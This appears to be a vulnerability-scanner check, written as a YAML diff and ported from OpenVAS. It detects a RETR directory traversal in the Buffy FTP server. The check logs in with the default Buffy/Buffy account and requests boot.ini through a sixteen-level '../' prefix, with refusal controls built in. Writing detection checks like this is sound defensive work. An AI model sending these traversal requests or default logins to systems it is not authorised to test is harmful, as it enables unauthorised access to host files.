@@ -1,0 +1,217 @@
+# Buffy FTP server — RETR directory traversal (no CVE)
+#
+# The Buffy FTP server does not keep RETR inside its FTP root: a path made of many "../" reaches the Windows host,
+# so RETR <16 x ../>boot.ini returns the system's boot.ini.
+#
+# Detection (QoD 75, read-only): on a server whose greeting names "Buffy", log in with the server's default
+# account (Buffy / Buffy, the one the source check uses) and
+#   1. control: RETR boot.ini with no prefix must be refused (a server rooted at the system drive serves it
+#      anyway and is not reported);
+#   2. RETR with the sixteen-"../" prefix: the data connection must carry the "[boot loader]" header of boot.ini;
+#   3. control: the same prefix followed by a random absent directory must be refused as well, so a server that
+#      serves boot.ini for every RETR is not reported.
+# Only PASV, RETR of boot.ini and QUIT are sent; the file content is never recorded, only a marker.
+#
+# Ported from OpenVAS/Greenbone NASL 2010/gb_buffy_44577.nasl (GPL-2.0-only);
+# improvements: the file is read on the data connection and two refusal controls are applied.
+uid: 42c5b83a-e3d9-4cdd-ad4c-e09194acf9c3
+name: "Buffy FTP server RETR directory traversal reads boot.ini"
+description: |
+  The Buffy FTP server does not keep file requests inside the FTP root: RETR with a long "../" prefix returns files
+  of the Windows host.
+
+  On a server whose greeting names Buffy, this check logs in with the default account, requests boot.ini with
+  no prefix (it must be refused), then with a sixteen-level "../" prefix over a passive data connection, requiring
+  the "[boot loader]" header on the data connection. The same traversal through a random absent directory must be
+  refused as well. Only boot.ini is read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [buffy, ftp, directory-traversal, windows]
+services: [ftp]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2010/gb_buffy_44577.nasl (GPL-2.0-only)
+
+steps:
+  - id: tok
+    action: script
+    code: 'rand_hex(6)'
+    store_as: tok
+
+  - id: init-acc
+    action: set_var
+    var_name: acc
+    var_value: {plain: false, plain_refused: false, trav: false, absent: false, absent_refused: false}
+
+  - id: open
+    action: tcp_open
+    handle: ftp
+    port: "{{port}}"
+    read_banner: true
+    timeout_secs: 10
+    store_as: ftpo
+
+  - id: login
+    action: tcp_send
+    condition: 'ftpo.connected == true && type_of(ftpo.banner) == "string" && stridx(ftpo.banner, "Buffy") >= 0'
+    handle: ftp
+    send: "USER Buffy\r\n"
+    timeout_secs: 5
+    store_as: user_r
+
+  - id: pass
+    action: tcp_send
+    condition: 'type_of(user_r.response) == "string" && ereg("^(331|230)", user_r.response)'
+    handle: ftp
+    send: "PASS Buffy\r\n"
+    timeout_secs: 5
+    store_as: pass_r
+
+  - id: init-phase
+    action: set_var
+    var_name: ph_ok
+    var_value: false
+    loop:
+      over: ["plain", "trav", "absent"]
+      var: ph
+
+  - id: init-pasv
+    action: set_var
+    var_name: pasv_r
+    var_value: {response: ""}
+
+  - id: init-dopen
+    action: set_var
+    var_name: dopen
+    var_value: {connected: false}
+
+  - id: init-retr
+    action: set_var
+    var_name: retr_r
+    var_value: {response: ""}
+
+  - id: init-dat
+    action: set_var
+    var_name: dat_r
+    var_value: {response: ""}
+
+  - id: init-fin
+    action: set_var
+    var_name: fin_r
+    var_value: {response: ""}
+
+  - id: pasv
+    action: tcp_send
+    condition: 'type_of(pass_r.response) == "string" && ereg("^230", pass_r.response)'
+    handle: ftp
+    send: "PASV\r\n"
+    timeout_secs: 5
+    store_as: pasv_r
+
+  - id: port
+    action: script
+    store_as: dport
+    code: |
+      let t = if type_of(pasv_r.response) == "string" { pasv_r.response } else { "" };
+      let p = 0;
+      let m = eregmatch("(?m)^227 [^\r\n]*?\\d+,\\d+,\\d+,\\d+,(\\d+),(\\d+)", t);
+      if m.len() > 2 { p = int(m[1]) * 256 + int(m[2]); }
+      if p <= 0 || p >= 65536 { p = 0; }
+      p
+
+  - id: dopen
+    action: tcp_open
+    condition: "dport > 0"
+    handle: data
+    port: "{{dport}}"
+    timeout_secs: 10
+    store_as: dopen
+
+  - id: fname
+    action: script
+    store_as: rname
+    code: |
+      let p = "";
+      if ph == "trav" { p = "../../../../../../../../../../../../../../../../"; }
+      if ph == "absent" { p = "../../../../../../../../../../../../../../../../noctis-absent-" + tok + "/"; }
+      p + "boot.ini"
+
+  - id: retr
+    action: tcp_send
+    condition: "dopen.connected == true"
+    handle: ftp
+    send: "RETR {{rname}}\r\n"
+    timeout_secs: 5
+    store_as: retr_r
+
+  - id: dat
+    action: tcp_send
+    condition: "dopen.connected == true"
+    handle: data
+    send: ""
+    timeout_secs: 3
+    store_as: dat_r
+
+  - id: dclose
+    action: tcp_close
+    handle: data
+
+  - id: fin
+    action: tcp_send
+    condition: 'dopen.connected == true && type_of(retr_r.response) == "string" && ereg("^1[0-9][0-9]", retr_r.response) && !ereg("(^|\\n)[2-5][0-9][0-9][ -]", retr_r.response)'
+    handle: ftp
+    send: ""
+    timeout_secs: 3
+    store_as: fin_r
+
+  - id: res
+    action: script
+    store_as: acc
+    code: |
+      let r = "";
+      if type_of(retr_r.response) == "string" { r += retr_r.response; }
+      if type_of(fin_r.response) == "string" { r += "\n" + fin_r.response; }
+      let d = if type_of(dat_r.response) == "string" { dat_r.response } else { "" };
+      let file = ereg("(?i)\\[boot loader\\]", d);
+      let refused = ereg("(^|\n)(550|553|450|530)[ -]", r);
+      let a = acc;
+      if ph == "plain" { a.plain = file; a.plain_refused = refused; }
+      if ph == "trav" && file { a.trav = true; }
+      if ph == "absent" { a.absent = file; a.absent_refused = refused; }
+      a
+
+  - id: verdict
+    action: script
+    condition: 'ph == "absent"'
+    store_as: v
+    code: |
+      #{ ok: acc.plain == false && acc.plain_refused == true && acc.trav == true && acc.absent == false && acc.absent_refused == true }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: 'ph == "absent" && v.ok'
+    on_match:
+      finding:
+        title: "Buffy FTP server RETR directory traversal"
+        description: "RETR with a traversal prefix returned boot.ini on the data connection, while the same RETR without a prefix and a traversal through an absent directory were refused: the server lets a file request leave its FTP root."
+        remediation: "Do not expose the Buffy FTP server to untrusted networks and change its default account; replace it with a maintained FTP server."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "Buffy FTP server: RETR with a traversal prefix returned the boot.ini header on the data connection; the plain RETR and an absent-directory traversal were refused"
+      stop: true
+
+  - id: quit
+    action: tcp_send
+    condition: 'ph == "absent" && ftpo.connected == true'
+    handle: ftp
+    send: "QUIT\r\n"
+    timeout_secs: 3
+
+  - id: close
+    action: tcp_close
+    condition: 'ph == "absent"'
+    handle: ftp
